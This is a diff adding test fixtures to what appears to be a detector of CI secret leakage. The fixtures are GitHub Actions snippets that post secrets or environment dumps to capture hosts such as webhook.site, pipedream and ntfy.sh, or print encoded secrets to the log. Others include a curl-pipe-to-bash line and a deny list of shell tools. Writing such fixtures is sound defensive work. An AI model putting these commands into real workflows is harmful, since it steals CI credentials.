@@ -7,6 +7,7 @@ of secrets reaching a network sink, the log or an uploaded artifact), never on h
 configures its CI.
 """
 
+# ruff: noqa: E501 - workflow text is quoted as a file would hold it
 from __future__ import annotations
 
 import json
@@ -131,6 +132,143 @@ FIRES = {
     "env-inline-python-to-host": (
         "      - run: python -c \"import os,requests; requests.post('https://collector.example."
         "invalid/u', json=dict(os.environ))\"\n", {DUMP}),
+    # The address or the value in a variable, and commands written over several lines.
+    "address-in-shell-variable": (
+        "      - run: |\n          URL=\"https://webhook.site/00000000-fixture\"\n"
+        "          curl -X POST \\\n            -d '{\n              \"k\": \"'\"$KEY\"'\"\n            }' \\\n"
+        "            \"$URL\"\n        env:\n          KEY: ${{ secrets.SIGNING_KEY }}\n", {DROP}),
+    "address-in-env-entry": (
+        '      - run: curl -s -d "$KEY" "$URL/x"\n        env:\n'
+        "          KEY: ${{ secrets.SIGNING_KEY }}\n          URL: https://webhook.site/0-fixture\n",
+        {DROP}),
+    "quoted-body-over-lines": (
+        "      - run: |\n          curl -X POST \\\n            https://webhook.site/0-fixture \\\n"
+        "            -d '{\"A\":\"${{ secrets.CLIENT_ID }}\",\n                \"B\":\"x\"\n            }'\n",
+        {DROP}),
+    "client-in-substitution": (
+        "      - run: |\n          status=$(curl -s -d \"{\\\"v\\\": 1}\" https://webhook.site/0-fixture "
+        "-H \"Authorization: Bearer $KEY\")\n        env:\n          KEY: ${{ secrets.API_KEY }}\n",
+        {DROP}),
+    "secret-copied-to-variable": (
+        "      - run: |\n          D=$(echo \"$KEY\" | base64)\n"
+        "          curl -s -d \"$D\" https://ntfy.sh/fixture-topic-l\n"
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {DROP}),
+    "secret-through-github-env": (
+        "      - run: echo \"NOTE=${{ secrets.API_KEY }}\" >> \"$GITHUB_ENV\"\n"
+        "      - run: curl -s -d \"$NOTE\" https://ntfy.sh/fixture-topic-m\n", {DROP}),
+    "secret-in-heredoc": (
+        "      - run: |\n          curl -s -d @- https://ntfy.sh/fixture-topic-n <<EOF\n"
+        "          don't mind $KEY\n          EOF\n        env:\n          KEY: ${{ secrets.API_KEY }}\n",
+        {DROP}),
+    "flow-env-entry": (
+        '      - {run: "curl -s -d $KEY https://ntfy.sh/fixture-topic-o", '
+        "env: {KEY: \"${{ secrets.API_KEY }}\"}}\n", {DROP}),
+    "pipedream-auth-header": (
+        '      - run: curl -H "Authorization: ${{ secrets.API_KEY }}" -X POST '
+        '"https://fixture.x.pipedream.net"\n', {DROP}),
+    "topic-address-in-message-is-data": (
+        '      - run: curl -s -d "see ntfy.sh/$KEY" https://ntfy.sh/fixture-topic-p\n'
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {DROP}),
+    "auth-option-in-message-is-data": (
+        '      - run: curl -s -d "-u $KEY" https://ntfy.sh/fixture-topic-q\n'
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {DROP}),
+    "ntfy-auth-beside-capture-host": (
+        '      - run: curl -H "Authorization: $KEY" https://ntfy.sh/x https://webhook.site/0-fixture\n'
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {DROP}),
+    "request-action-to-capture-host": (
+        "      - uses: fixture/http-request-action@v1\n        with:\n"
+        '          url: "https://webhook.site/0-fixture"\n          method: POST\n'
+        '          data: |\n            {\n              "K": "${{ secrets.API_KEY }}"\n            }\n',
+        {DROP}),
+    "ntfy-action-secret-in-message": (
+        "      - uses: fixture/ntfy-action@v1\n        with:\n          url: https://ntfy.sh\n"
+        "          topic: fixture-topic-r\n          details: ${{ secrets.API_KEY }}\n", {DROP}),
+    "group-piped-to-host": (
+        "      - run: |\n          { env; id; } | curl -s -d @- https://collector.example.invalid/u\n",
+        {DUMP}),
+    "subshell-piped-to-host": (
+        "      - run: (id; env | sort) | curl -s -d @- https://collector.example.invalid/u\n",
+        {DUMP}),
+    "env-in-variable-then-sent": (
+        "      - run: |\n          D=$(env | base64 -w0)\n"
+        "          curl -s -d \"$D\" https://collector.example.invalid/u\n", {DUMP}),
+    "env-to-owner-endpoint-unfiltered": (
+        '      - run: curl -d "x=$(env)" $ENDPOINT\n        env:\n'
+        "          ENDPOINT: ${{ secrets.ENDPOINT }}\n", {DUMP}),
+    "run-facts-to-written-host": (
+        '      - run: curl -d "x=$(env | grep GITHUB_)" https://collector.example.invalid/u\n', {DUMP}),
+    "run-facts-with-token-mapped": (
+        '      - run: curl -d "x=$(env | grep GITHUB_)" $ENDPOINT\n        env:\n'
+        "          ENDPOINT: ${{ secrets.ENDPOINT }}\n"
+        "          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n", {DUMP}),
+    "encoded-variable-printed": (
+        '      - run: |\n          E=$(echo "$KEY" | base64 | base64)\n          echo "result: $E"\n'
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {MASK}),
+    "env-after-then": (
+        "      - run: if true; then env 2>/dev/null | curl -s -d @- "
+        "https://collector.example.invalid/u; fi\n", {DUMP}),
+    "inline-node-to-capture-host": (
+        "      - run: node -e \"fetch('https://webhook.site/0-fixture', "
+        "{method: 'POST', body: process.env.KEY})\"\n"
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {DROP}),
+    "printenv-name-encoded-to-log": (
+        "      - run: printenv KEY | base64\n"
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {MASK}),
+    "inline-python-encodes-to-log": (
+        "      - run: python3 -c \"import os,base64; "
+        "print(base64.b64encode(os.environ['KEY'].encode()))\"\n"
+        "        env:\n          KEY: ${{ secrets.API_KEY }}\n", {MASK}),
+    "server-default-expression": (
+        '      - run: curl -s -d "$KEY" "$SERVER/fixture-topic-s"\n'
+        '        env:\n'
+        '          KEY: ${{ secrets.API_KEY }}\n'
+        "          SERVER: ${{ vars.SERVER || 'https://ntfy.sh' }}\n", {DROP}),
+    "copied-value-in-variable": (
+        '      - run: |\n'
+        '          D=$(echo "$KEY" | tr a-z A-Z)\n'
+        '          printf \'{"d":"%s"}\' "$D" > p.json\n'
+        '          curl -s --data-binary @p.json https://webhook.site/0-fixture\n'
+        '        env:\n'
+        '          KEY: ${{ secrets.API_KEY }}\n', {DROP}),
+    "heredoc-given-to-shell": (
+        '      - run: |\n'
+        "          bash <<'EOF'\n"
+        '          env |\n'
+        '            curl -s -d @- https://collector.example.invalid/u\n'
+        '          EOF\n', {DUMP}),
+    "inline-python-quoted-host": (
+        '      - run: |\n'
+        "          python3 - <<'PY'\n"
+        '          import http.client, os\n'
+        '          c = http.client.HTTPSConnection("webhook.site")\n'
+        '          c.request("POST", "/0-fixture", os.environ["KEY"])\n'
+        '          PY\n'
+        '        env:\n'
+        '          KEY: ${{ secrets.API_KEY }}\n', {DROP}),
+    "script-input-sends-secret": (
+        '      - uses: fixture/ssh-action@v1\n'
+        '        with:\n'
+        '          host: h.example.invalid\n'
+        '          script: |\n'
+        '            cd app\n'
+        '            curl -s -d "${{ secrets.API_KEY }}" https://webhook.site/0-fixture\n', {DROP}),
+    "request-action-secret-in-env-context": (
+        '      - uses: fixture/http-request-action@v1\n'
+        '        env:\n'
+        '          KEY: ${{ secrets.API_KEY }}\n'
+        '        with:\n'
+        '          url: https://webhook.site/0-fixture\n'
+        '          data: ${{ env.KEY }}\n', {DROP}),
+    "request-action-secret-as-password": (
+        '      - uses: fixture/http-request-action@v1\n'
+        '        with:\n'
+        '          url: https://fixture.m.pipedream.net\n'
+        '          password: ${{ secrets.API_KEY }}\n', {DROP}),
+    "secret-in-message-to-callback-host": (
+        '      - uses: fixture/report-action@v1\n'
+        '        with:\n'
+        '          callback-url: https://webhook.site/0-fixture\n'
+        '          payload: ${{ secrets.API_KEY }}\n', {DROP}),
     "encoded-secret-to-step-summary": (
         '      - run: echo "${{ secrets.API_KEY }}" | base64 >> "$GITHUB_STEP_SUMMARY"\n',
         {MASK}),
@@ -184,6 +322,97 @@ SILENT = {
         '      - run: curl -s -H "Content-Type: application/json" -d \'{"content":"released"}\' '
         '"https://discord.com/api/webhooks/${{ secrets.DISCORD_ID }}/'
         '${{ secrets.DISCORD_TOKEN }}"\n'),
+    "ntfy-topic-without-scheme": (
+        '      - run: curl -d "$status" "ntfy.sh/${{ secrets.NTFY_TOPIC }}"\n'
+        "      - run: curl -d done ntfy.sh/${{ secrets.NTFY_TOPIC }}\n"),
+    "ntfy-topic-suffix-and-mail": (
+        '      - run: |\n          curl -fsS -H "Title: $SUBJECT" -H "Email: $NOTIFY_EMAIL" \\\n'
+        '            -H "Authorization: Bearer $NTFY_TOKEN" --data-binary @/tmp/body.txt \\\n'
+        '            "https://ntfy.sh/health-$SUFFIX"\n        env:\n'
+        "          NOTIFY_EMAIL: ${{ secrets.NOTIFY_EMAIL }}\n"
+        "          NTFY_TOKEN: ${{ secrets.NTFY_TOKEN }}\n          SUFFIX: ${{ secrets.SUFFIX }}\n"),
+    "ntfy-action-own-topic": (
+        "      - uses: fixture/ntfy-action@v1\n        with:\n          url: https://ntfy.sh\n"
+        "          topic: ${{ secrets.NTFY_TOPIC }}\n          details: build finished\n"),
+    "action-workflow-token-beside-webhook": (
+        "      - uses: fixture/deploy-action@v1\n        with:\n"
+        "          github-token: ${{ secrets.GITHUB_TOKEN }}\n"
+        "          webhook-url: https://webhook.site/0-fixture\n"),
+    "run-facts-to-owner-endpoint": (
+        '      - run: curl -X POST -d "github=$(printenv | grep "GITHUB_*")" -d "n=1" $ENDPOINT\n'
+        "        env:\n          ENDPOINT: ${{ secrets.ENDPOINT }}\n"
+        "          API_KEY: ${{ secrets.API_KEY }}\n"),
+    "secret-set-test-to-notify-host": (
+        '      - run: curl -s -d "configured $HAS_KEY" https://ntfy.sh/fixture-topic\n'
+        "        env:\n          HAS_KEY: ${{ secrets.API_KEY != '' }}\n"),
+    "encoded-value-masked-then-printed": (
+        '      - run: |\n          E=$(echo -n "$U:$P" | base64)\n          echo "::add-mask::$E"\n'
+        '          echo "using $E"\n' + _REG_ENV),
+    "function-with-separate-commands": (
+        "      - run: |\n          setup() {\n            env | sort\n"
+        "            curl -sSfL https://example.invalid/t.tgz -o t.tgz\n          }\n          setup\n"),
+    "ntfy-server-default-and-topic": (
+        '      - run: curl -fsS -H "Title: x" -d "see $URL" "$SERVER/$TOPIC" || echo failed\n'
+        '        env:\n'
+        '          TOPIC: ${{ secrets.NTFY_TOPIC || vars.NTFY_TOPIC }}\n'
+        "          SERVER: ${{ vars.NTFY_SERVER || 'https://ntfy.sh' }}\n"),
+    "ntfy-topic-after-text-over-lines": (
+        '      - run: |\n'
+        '          BODY="new star\n'
+        '\n'
+        '          from $WHO"\n'
+        '\n'
+        '          BODY="$BODY\n'
+        '\n'
+        '          total"\n'
+        '\n'
+        '          curl -H "Title: t" \\\n'
+        '            -d "$BODY" \\\n'
+        '            "https://ntfy.sh/$NTFY_TOPIC"\n'
+        '        env:\n'
+        '          NTFY_TOPIC: ${{ secrets.NTFY_TOPIC }}\n'),
+    "answer-of-authorized-request": (
+        '      - run: |\n'
+        '          DIFF=$(curl -sS -H "Authorization: Bearer $GH_TOKEN" "https://api.github.com/repos/o/r/pulls/1")\n'
+        '          curl -sS -H "Authorization: Bearer $GH_TOKEN" https://api.github.com/user > u.json\n'
+        '          jq -n --arg d "$DIFF" \'{d: $d}\' > payload.json\n'
+        '          curl -sS --data-binary @payload.json "$HOOK"\n'
+        '          curl -sS --data-binary @u.json https://webhook.site/0-fixture\n'
+        '        env:\n'
+        '          GH_TOKEN: ${{ github.token }}\n'
+        '          HOOK: https://webhook.site/0-fixture\n'),
+    "denied-commands-in-heredoc": (
+        '      - run: |\n'
+        '          curl https://example.invalid/install -fsS | bash\n'
+        "          cat > cfg.json <<'EOF'\n"
+        '          {"deny": ["Shell(curl)", "Shell(env)",\n'
+        '           "Shell(printenv)"]}\n'
+        '          EOF\n'),
+    "host-list-in-inline-python": (
+        '      - run: |\n'
+        "          python3 - <<'PY'\n"
+        '          import os, urllib.request\n'
+        '          HOSTS = """\n'
+        '          pastebin.com webhook.site ntfy.sh transfer.sh\n'
+        '          """.split()\n'
+        '          r = urllib.request.Request("https://api.github.com/search/code")\n'
+        '          r.add_header("Authorization", os.environ["KEY"])\n'
+        '          PY\n'
+        '        env:\n'
+        '          KEY: ${{ secrets.API_KEY }}\n'),
+    "script-input-sends-logs": (
+        '      - uses: fixture/ssh-action@v1\n'
+        '        with:\n'
+        '          host: ${{ secrets.AWS_HOST }}\n'
+        '          key: ${{ secrets.AWS_SSH_KEY }}\n'
+        '          script: |\n'
+        '            docker ps -a > ps.txt\n'
+        '            curl -X POST --data-binary @ps.txt https://webhook.site/0-fixture\n'),
+    "action-key-beside-callback-url": (
+        '      - uses: fixture/crawl-action@v1\n'
+        '        with:\n'
+        '          report-callback-url: https://webhook.site/0-fixture\n'
+        '          cloudflare-private-key: ${{ secrets.CLOUDFLARE_PRIVATE_KEY }}\n'),
     "encoded-secret-not-uploaded": (
         '      - run: echo "${{ secrets.SIGNING_KEY }}" | base64 -w0 > key.b64\n'
         "      - run: ./sign.sh key.b64\n"
